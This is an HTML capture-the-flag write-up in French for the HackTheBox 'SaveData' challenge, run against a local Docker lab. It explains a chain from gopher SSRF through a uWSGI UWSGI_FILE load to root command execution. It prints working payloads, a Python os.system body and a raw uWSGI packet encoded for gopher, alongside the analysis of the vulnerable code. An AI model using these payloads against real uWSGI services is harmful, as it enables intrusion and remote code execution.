@@ -1,0 +1,576 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CTF Write-up — IOI SaveData</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Rajdhani:wght@400;600;700&family=Space+Mono:ital,wght@0,400;0,700;1,400&display=swap');
+
+  :root {
+    --bg:       #0b0c10;
+    --surface:  #111318;
+    --card:     #161b22;
+    --border:   #1f2937;
+    --accent:   #00ffa3;
+    --accent2:  #ff4d6d;
+    --accent3:  #5e81f4;
+    --text:     #cdd6f4;
+    --muted:    #6b7280;
+    --tag-bg:   #1a2035;
+  }
+
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Rajdhani', sans-serif;
+    font-size: 17px;
+    line-height: 1.75;
+    min-height: 100vh;
+  }
+
+  body::before {
+    content: '';
+    position: fixed; inset: 0;
+    background-image: url("data:image/svg+xml,%3Csvg viewBox='0 0 200 200' xmlns='http://www.w3.org/2000/svg'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.85' numOctaves='4' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)' opacity='0.03'/%3E%3C/svg%3E");
+    pointer-events: none;
+    z-index: 0;
+  }
+
+  body::after {
+    content: '';
+    position: fixed; inset: 0;
+    background: repeating-linear-gradient(
+      0deg,
+      transparent,
+      transparent 2px,
+      rgba(0,255,163,0.012) 2px,
+      rgba(0,255,163,0.012) 4px
+    );
+    pointer-events: none;
+    z-index: 1;
+  }
+
+  .page-wrap {
+    position: relative;
+    z-index: 2;
+    max-width: 900px;
+    margin: 0 auto;
+    padding: 3rem 2rem 6rem;
+  }
+
+  /* ── Header ── */
+  header {
+    border-bottom: 1px solid var(--border);
+    padding-bottom: 2rem;
+    margin-bottom: 3rem;
+  }
+
+  .category-tag {
+    display: inline-block;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.75rem;
+    letter-spacing: 0.18em;
+    text-transform: uppercase;
+    color: var(--accent);
+    background: rgba(0,255,163,0.08);
+    border: 1px solid rgba(0,255,163,0.25);
+    padding: 0.25rem 0.75rem;
+    border-radius: 2px;
+    margin-bottom: 1.2rem;
+  }
+
+  h1 {
+    font-family: 'Space Mono', monospace;
+    font-size: clamp(2rem, 5vw, 3.2rem);
+    font-weight: 700;
+    line-height: 1.1;
+    color: #fff;
+    letter-spacing: -0.02em;
+    margin-bottom: 1rem;
+  }
+
+  h1 span.hl { color: var(--accent); }
+
+  .meta-row {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 1.5rem;
+    margin-top: 1.25rem;
+  }
+
+  .meta-item {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    color: var(--muted);
+  }
+
+  .meta-item strong { color: var(--text); font-weight: 400; }
+
+  .chall-desc {
+    margin-top: 1.5rem;
+    padding: 1.25rem 1.5rem;
+    background: var(--card);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    font-style: italic;
+    color: #a0aec0;
+    font-size: 0.95rem;
+    line-height: 1.8;
+  }
+
+  /* ── Flag box ── */
+  .flag-box {
+    margin: 2.5rem 0;
+    padding: 1.5rem 2rem;
+    background: linear-gradient(135deg, rgba(0,255,163,0.07) 0%, rgba(94,129,244,0.07) 100%);
+    border: 1px solid rgba(0,255,163,0.3);
+    border-radius: 8px;
+    text-align: center;
+  }
+
+  .flag-box .flag-label {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.7rem;
+    letter-spacing: 0.2em;
+    text-transform: uppercase;
+    color: var(--accent);
+    margin-bottom: 0.6rem;
+  }
+
+  .flag-box .flag-value {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 1.3rem;
+    color: #fff;
+    letter-spacing: 0.05em;
+    word-break: break-all;
+  }
+
+  .flag-box .flag-value .word { color: var(--accent); }
+
+  /* ── Section headings ── */
+  h2 {
+    font-family: 'Space Mono', monospace;
+    font-size: 1.35rem;
+    font-weight: 700;
+    color: #fff;
+    margin: 3rem 0 1.25rem;
+    display: flex;
+    align-items: center;
+    gap: 0.75rem;
+  }
+
+  h2::before {
+    content: '';
+    display: block;
+    width: 4px;
+    height: 1.4em;
+    border-radius: 2px;
+  }
+  h2.w1::before  { background: var(--accent); }
+  h2.w2::before  { background: var(--accent2); }
+  h2.w3::before  { background: var(--accent3); }
+  h2.w4::before  { background: #f9c74f; }
+  h2.intro::before { background: var(--muted); }
+
+  h3 {
+    font-family: 'Rajdhani', sans-serif;
+    font-weight: 700;
+    font-size: 1rem;
+    color: var(--muted);
+    letter-spacing: 0.12em;
+    text-transform: uppercase;
+    margin: 1.75rem 0 0.6rem;
+  }
+
+  p { margin-bottom: 1rem; }
+
+  /* ── Steps ── */
+  .step-list {
+    list-style: none;
+    counter-reset: steps;
+    padding: 0;
+  }
+
+  .step-list li {
+    counter-increment: steps;
+    position: relative;
+    padding: 0.9rem 1.2rem 0.9rem 3.5rem;
+    margin-bottom: 0.6rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    font-size: 0.95rem;
+  }
+
+  .step-list li::before {
+    content: counter(steps, decimal-leading-zero);
+    position: absolute;
+    left: 1rem;
+    top: 50%;
+    transform: translateY(-50%);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.78rem;
+    color: var(--accent);
+    letter-spacing: 0.05em;
+  }
+
+  /* ── Image cards ── */
+  .img-card {
+    margin: 1.5rem 0;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    overflow: hidden;
+  }
+
+  .img-card img { width: 100%; display: block; }
+
+  .img-card figcaption {
+    padding: 0.7rem 1.1rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.76rem;
+    color: var(--muted);
+    border-top: 1px solid var(--border);
+    letter-spacing: 0.04em;
+  }
+
+  .img-card figcaption .fig-id { color: var(--accent); margin-right: 0.5rem; }
+
+  /* ── Code / mono ── */
+  code {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88em;
+    color: var(--accent);
+    background: rgba(0,255,163,0.06);
+    padding: 0.1em 0.4em;
+    border-radius: 3px;
+  }
+
+  .code-block {
+    background: #0d1117;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 1.1rem 1.4rem;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.85rem;
+    color: #a6e3a1;
+    overflow-x: auto;
+    margin: 1rem 0;
+    line-height: 1.7;
+    white-space: pre;
+  }
+
+  .code-block .comment { color: var(--muted); }
+  .code-block .keyword { color: var(--accent3); }
+  .code-block .string  { color: #f9e2af; }
+  .code-block .number  { color: var(--accent2); }
+
+  /* ── Callout ── */
+  .callout {
+    display: flex;
+    gap: 1rem;
+    padding: 1rem 1.25rem;
+    border-radius: 6px;
+    margin: 1.25rem 0;
+    font-size: 0.93rem;
+  }
+
+  .callout.info { background: rgba(94,129,244,0.08);  border-left: 3px solid var(--accent3); }
+  .callout.warn { background: rgba(255,77,109,0.08);  border-left: 3px solid var(--accent2); }
+  .callout.tip  { background: rgba(0,255,163,0.07);   border-left: 3px solid var(--accent);  }
+
+  .callout-icon { font-size: 1.1rem; line-height: 1.75; flex-shrink: 0; }
+
+  /* ── Divider ── */
+  hr { border: none; border-top: 1px solid var(--border); margin: 2.5rem 0; }
+
+  /* ── Summary table ── */
+  .summary-table {
+    width: 100%;
+    border-collapse: collapse;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.82rem;
+    margin: 1rem 0;
+  }
+
+  .summary-table th {
+    text-align: left;
+    padding: 0.6rem 1rem;
+    background: var(--tag-bg);
+    color: var(--muted);
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    font-weight: 400;
+    border-bottom: 1px solid var(--border);
+  }
+
+  .summary-table td { padding: 0.7rem 1rem; border-bottom: 1px solid var(--border); color: var(--text); vertical-align: top; }
+  .summary-table tr:last-child td { border-bottom: none; }
+
+  .badge {
+    display: inline-block;
+    padding: 0.15rem 0.55rem;
+    border-radius: 3px;
+    font-size: 0.75rem;
+    font-family: 'Share Tech Mono', monospace;
+  }
+
+  .badge.green { background: rgba(0,255,163,0.12);  color: var(--accent);  border: 1px solid rgba(0,255,163,0.25); }
+  .badge.red   { background: rgba(255,77,109,0.12); color: var(--accent2); border: 1px solid rgba(255,77,109,0.25); }
+  .badge.blue  { background: rgba(94,129,244,0.12); color: var(--accent3); border: 1px solid rgba(94,129,244,0.25); }
+
+  /* ── Glow line separator ── */
+  .glow-sep {
+    height: 1px;
+    background: linear-gradient(90deg, transparent, var(--accent), transparent);
+    margin: 3rem 0;
+    opacity: 0.4;
+  }
+
+  /* ── Math / highlight block ── */
+  .math-block {
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 0.88rem;
+    background: var(--card);
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--accent3);
+    border-radius: 0 6px 6px 0;
+    padding: 0.9rem 1.4rem;
+    margin: 1rem 0;
+    color: #b0c4f5;
+    line-height: 2;
+  }
+</style>
+</head>
+<body>
+<div class="page-wrap">
+
+  <!-- ══ HEADER ══ -->
+  <header>
+    <div class="category-tag">Web · SSRF gopher → uWSGI → RCE</div>
+    <h1>IOI <span class="hl">SaveData</span></h1>
+
+    <div class="meta-row">
+      <span class="meta-item">Event <strong>HackTheBox</strong></span>
+      <span class="meta-item">Category <strong>Web</strong></span>
+      <span class="meta-item">Cible <strong>http://127.0.0.1:1337/</strong></span>
+    </div>
+
+    <blockquote class="chall-desc">
+      « IOI SaveGame Manager » (auteur <em>rayhan0x01</em>, challenge HTB <strong>SaveData</strong>) est une appli
+      Flask servie par uWSGI derrière nginx. L'import de profil fait une requête côté serveur (SSRF via pycurl)
+      avec des filtres de <em>scheme</em> / <em>host</em> cassés. En parlant au socket uWSGI interne
+      (<code>127.0.0.1:5000</code>) via <code>gopher://</code>, on injecte un paquet uWSGI brut qui force le
+      chargement d'un fichier Python arbitraire (variable magique <code>UWSGI_FILE</code>), écrit au préalable via
+      <code>/update</code>. Ce payload exécute le binaire setuid <code>/readflag</code> et déverse le flag dans un
+      profil lisible publiquement. Chaîne de 4 bugs → RCE.
+    </blockquote>
+  </header>
+
+  <!-- ══ OVERVIEW ══ -->
+  <h2 class="intro">Overview</h2>
+
+  <p>
+    La cible est <code>http://127.0.0.1:1337/</code> (instance Docker locale,
+    <code>build-docker.sh</code> → <code>-p 1337:80</code>). Le flag affiché ici est un
+    <strong>placeholder local</strong> — voir la note d'honnêteté en bas de page.
+  </p>
+
+  <p>
+    L'exploitation enchaîne <strong>quatre bugs</strong> : un filtre de <em>scheme</em> inopérant, un filtre de
+    <em>host</em> contournable, une écriture de fichier arbitraire sur les profils, puis le chargement d'un
+    module Python arbitraire via la variable magique uWSGI <code>UWSGI_FILE</code> atteinte par SSRF
+    <code>gopher://</code> vers le socket interne.
+  </p>
+
+  <ol class="step-list">
+    <li><strong>SSRF → socket uWSGI interne</strong> — l'import de profil (<code>pycurl</code>) laisse passer
+        tous les schemes et accepte <code>127.0.0.1:5000</code> malgré le filtre de host.</li>
+    <li><strong>Écriture de payload</strong> — <code>/update</code> écrit le corps brut dans un profil
+        inscriptible, où l'on stocke un module WSGI/Python.</li>
+    <li><strong>RCE</strong> — le paquet uWSGI injecté par gopher force <code>UWSGI_FILE</code> → le fichier est
+        chargé et exécute <code>/readflag</code> (setuid root), dont la sortie est déversée dans un profil
+        lisible publiquement.</li>
+  </ol>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ RECON ══ -->
+  <h2 class="w1">Reconnaissance</h2>
+
+  <h3>Stack &amp; surface</h3>
+
+  <ol class="step-list">
+    <li>Flask + <code>uWSGI 2.0.21</code> + nginx, Python 3.8 (<code>Dockerfile</code>,
+        <code>requirements.txt</code>).</li>
+    <li>uWSGI (<code>challenge/uwsgi.ini</code>) écoute en interne sur <code>socket = 127.0.0.1:5000</code>
+        (plugin python3), tourne en <code>www-data</code>.</li>
+    <li>Flag root-only : <code>/root/flag</code> (owner root) + binaire <code>/readflag</code>
+        <strong>setuid 4755</strong> (<code>setuid(0); system("cat /root/flag")</code>). Le dossier
+        <code>profiles/</code> appartient à <code>www-data</code> → inscriptible par l'appli.</li>
+  </ol>
+
+  <h3>Endpoints (challenge/application/blueprints/routes.py)</h3>
+
+<div class="code-block"><span class="keyword">GET</span>  /profiles/&lt;id&gt;          <span class="comment"># send_file du JSON (lecture)</span>
+<span class="keyword">POST</span> /profiles/&lt;id&gt;/update   <span class="comment"># écrit LE CORPS BRUT dans profiles/&lt;id&gt;.json (écriture arbitraire)</span>
+<span class="keyword">POST</span> /profiles/import        <span class="comment"># récupère une URL via get_profile() (SSRF)</span></div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ VULN ══ -->
+  <h2 class="w2">Vulnérabilité (dans le code)</h2>
+
+  <p>Tout est dans <code>challenge/application/util.py</code> (<code>get_profile</code>) :</p>
+
+  <h3>1 — Filtre de scheme inopérant</h3>
+
+<div class="code-block"><span class="keyword">if</span> <span class="keyword">not</span> filter(<span class="keyword">lambda</span> x: scheme <span class="keyword">in</span> x, (<span class="string">'http'</span>,<span class="string">' https'</span>)):</div>
+
+  <p>
+    <code>filter(...)</code> renvoie toujours un objet truthy → <code>not filter(...)</code> vaut toujours
+    <code>False</code>. <strong>Tous les schemes passent</strong> (<code>file://</code>, <code>gopher://</code>, …).
+  </p>
+
+  <h3>2 — Filtre de host contournable (SSRF localhost)</h3>
+
+<div class="code-block">domain = urlparse(url).hostname
+<span class="keyword">elif</span> domain <span class="keyword">and</span> <span class="keyword">not</span> domain == <span class="string">'ioi-corp.local'</span>:</div>
+
+  <p>
+    Avec <strong>un seul slash</strong> après le scheme — <code>gopher:/127.0.0.1:5000/...</code> —
+    <code>urlparse()</code> ne voit pas d'autorité <code>//</code> et renvoie <code>hostname=None</code>, donc le
+    <code>elif</code> est court-circuité (<code>domain</code> falsy). Pourtant <strong>libcurl se connecte bien à
+    <code>127.0.0.1:5000</code></strong>.
+  </p>
+
+  <div class="callout info">
+    <span class="callout-icon">🧭</span>
+    <span>La CVE-2023-24329 par espace de tête est inutile : la libcurl 7.64 présente rejette les octets de
+    contrôle.</span>
+  </div>
+
+  <h3>3 — Écriture de fichier</h3>
+
+  <p>
+    <code>routes.py</code>, <code>/profiles/&lt;id&gt;/update</code> : le corps est écrit tel quel dans
+    <code>profiles/&lt;id&gt;.json</code> → on y stocke un module Python/WSGI.
+  </p>
+
+  <h3>4 — RCE via variable magique uWSGI</h3>
+
+  <p>
+    Le paquet uWSGI brut injecté par gopher définit <code>UWSGI_FILE=/app/profiles/IOI-655321.json</code>, ce
+    qui fait charger/exécuter ce fichier comme application. Subtilité : il faut un <code>SCRIPT_NAME</code>
+    <strong>non vide</strong> (ex. <code>/pwn</code>) sinon la requête matche l'app déjà montée (id 0,
+    <code>wsgi:app</code>) et <code>UWSGI_FILE</code> est ignoré.
+  </p>
+
+  <div class="callout warn">
+    <span class="callout-icon">⚠️</span>
+    <span>Aucune séparation donnée/instruction côté SSRF, aucune liste blanche de scheme ou d'hôte effective, et
+    une écriture de profil non contrôlée : les quatre bugs s'enchaînent sans contournement supplémentaire.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ EXPLOIT ══ -->
+  <h2 class="w3">Exploitation</h2>
+
+  <h3>Étape 1 — Écrire le payload dans un profil inscriptible</h3>
+
+  <p><code>POST /profiles/IOI-655321/update</code></p>
+
+<div class="code-block">{<span class="string">"profileData"</span>: <span class="string">"import os\nos.system('/readflag &gt; /app/profiles/IOI-987655.json 2&gt;&amp;1')\ndef application(e, s):\n    s('200 OK', [('Content-Type', 'text/plain')])\n    return [b'pwned']\n"</span>}</div>
+
+  <h3>Étape 2 — Déclencher via SSRF gopher vers le socket uWSGI</h3>
+
+  <p><code>POST /profiles/import</code></p>
+
+<div class="code-block">{<span class="string">"profileURL"</span>: <span class="string">"gopher:/127.0.0.1:5000/_%00%FD%00%00%0A%00UWSGI_FILE%1D%00%2Fapp%2Fprofiles%2FIOI-655321.json%0B%00SCRIPT_NAME%04%00%2Fpwn%0C%00QUERY_STRING%00%00%0E%00REQUEST_METHOD%03%00GET%0B%00REQUEST_URI%04%00%2Fpwn%09%00PATH_INFO%01%00%2F%0F%00SERVER_PROTOCOL%08%00HTTP%2F1.1%0B%00SERVER_NAME%09%00localhost%0B%00SERVER_PORT%04%005000%09%00HTTP_HOST%0E%00127.0.0.1%3A5000%0B%00REMOTE_ADDR%09%00127.0.0.1"</span>}</div>
+
+  <p>
+    (La réponse <code>401 Not a valid save data file</code> est normale : le payload n'est pas du JSON.) uWSGI
+    charge le fichier, exécute <code>/readflag</code> (setuid root) et déverse le flag dans
+    <code>IOI-987655.json</code>.
+  </p>
+
+  <h3>Étape 3 — Lire le flag</h3>
+
+  <p><code>GET /profiles/IOI-987655</code> → contient la sortie de <code>/readflag</code>.</p>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ FLAG ══ -->
+  <h2 class="w4">Flag</h2>
+
+  <div class="flag-box">
+    <div class="flag-label">✓ Flag (placeholder local)</div>
+    <div class="flag-value">HTB{<span class="word">f4k3_fl4g_f0r_t3st1ng</span>}</div>
+  </div>
+
+  <div class="callout warn">
+    <span class="callout-icon">📌</span>
+    <span>Note d'honnêteté : la chaîne complète a bien abouti à la RCE et à la lecture du fichier flag, mais
+    uniquement contre l'<strong>instance Docker locale</strong>, où <code>flag.txt</code> est le placeholder
+    <code>HTB{f4k3_fl4g_f0r_t3st1ng}</code>. Aucun vrai flag HTB n'a été capturé ici — sur l'instance distante
+    officielle, le même exploit renverrait le flag réel.</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ SUMMARY ══ -->
+  <h2 class="intro">Résumé de la kill-chain</h2>
+
+  <table class="summary-table">
+    <tr><th>Étape</th><th>Primitive</th><th>Résultat</th></tr>
+    <tr>
+      <td>SSRF</td>
+      <td><span class="badge blue">filtres scheme/host cassés</span></td>
+      <td>gopher:// atteint 127.0.0.1:5000</td>
+    </tr>
+    <tr>
+      <td>Écriture</td>
+      <td><span class="badge blue">/update corps brut</span></td>
+      <td>module Python stocké dans un profil</td>
+    </tr>
+    <tr>
+      <td>RCE</td>
+      <td><span class="badge blue">UWSGI_FILE + SCRIPT_NAME</span></td>
+      <td>fichier chargé → /readflag setuid root</td>
+    </tr>
+    <tr>
+      <td>Exfiltration</td>
+      <td><span class="badge blue">GET /profiles/&lt;id&gt;</span></td>
+      <td>flag déversé dans un profil lisible</td>
+    </tr>
+  </table>
+
+  <div class="meta-row">
+    <span class="badge red">SSRF</span>
+    <span class="badge blue">gopher → uWSGI</span>
+    <span class="badge green">RCE setuid</span>
+  </div>
+
+  <div class="glow-sep"></div>
+
+  <!-- ══ FILES ══ -->
+  <h2 class="intro">Fichiers clés</h2>
+
+  <table class="summary-table">
+    <tr><th>Fichier</th><th>Rôle</th></tr>
+    <tr><td><code>challenge/application/util.py</code></td><td><code>get_profile()</code> : filtres scheme/host cassés (SSRF)</td></tr>
+    <tr><td><code>challenge/application/blueprints/routes.py</code></td><td><code>/update</code> (écriture arbitraire) et <code>/import</code> (déclencheur SSRF)</td></tr>
+    <tr><td><code>challenge/uwsgi.ini</code></td><td>socket interne <code>127.0.0.1:5000</code> (cible de la SSRF, RCE <code>UWSGI_FILE</code>)</td></tr>
+    <tr><td><code>config/readflag.c</code></td><td>binaire setuid root lisant <code>/root/flag</code></td></tr>
+    <tr><td><code>Dockerfile</code></td><td><code>/readflag</code> setuid 4755, <code>profiles/</code> chown <code>www-data</code></td></tr>
+  </table>
+
+  <hr>
+
+</div>
+</body>
+</html>
